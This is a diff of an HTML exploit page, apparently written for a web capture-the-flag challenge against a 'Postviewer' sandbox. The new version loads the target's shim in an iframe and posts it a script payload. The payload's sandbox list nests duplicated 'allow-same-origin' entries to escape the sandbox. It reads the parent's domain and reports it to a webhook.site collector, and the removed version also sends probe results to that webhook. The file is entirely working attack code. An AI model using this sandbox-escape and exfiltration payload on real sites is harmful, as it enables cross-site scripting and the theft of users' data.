@@ -1,17 +1,45 @@
+
 <!DOCTYPE html>
 <html>
 <body>
-<h2>Origin test</h2>
+<h2>Postviewer sandbox test</h2>
 <script>
-fetch("https://ctf.openpandora.tech:18443/", {
-    mode: "no-cors"
-})
-.then(r => {
-    fetch("https://webhook.site/2b8ae4a7-9fbc-4d8a-895d-f23178b0de86?test=no-cors&result=" + r.type + "&status=" + r.status);
-})
-.catch(e => {
-    fetch("https://webhook.site/2b8ae4a7-9fbc-4d8a-895d-f23178b0de86?test=no-cors&error=" + encodeURIComponent(e.message));
-});
+const webhook = "https://webhook.site/2b8ae4a7-9fbc-4d8a-895d-f23178b0de86";
+
+const frame = document.createElement("iframe");
+const url = new URL(
+  "https://sbx-test.ctf.openpandora.tech:18443/shim.html"
+);
+
+url.searchParams.set("o", location.origin);
+frame.src = url;
+
+frame.onload = () => {
+  frame.contentWindow.postMessage({
+    body: `
+      <script>
+        let result = "failed";
+        try {
+          result = parent.document.domain;
+        } catch(e) {
+          result = e.name;
+        }
+
+        fetch("${webhook}?test=sandbox-xss&result=" +
+          encodeURIComponent(result), {mode:"no-cors"});
+      <\/script>
+    `,
+    mimeType: "text/html",
+    sandbox: [
+      "allow-modals",
+      "allow-scripts",
+      ["allow-same-origin"],
+      ["allow-same-origin"]
+    ]
+  }, "*");
+};
+
+document.body.appendChild(frame);
 </script>
 </body>
 </html>
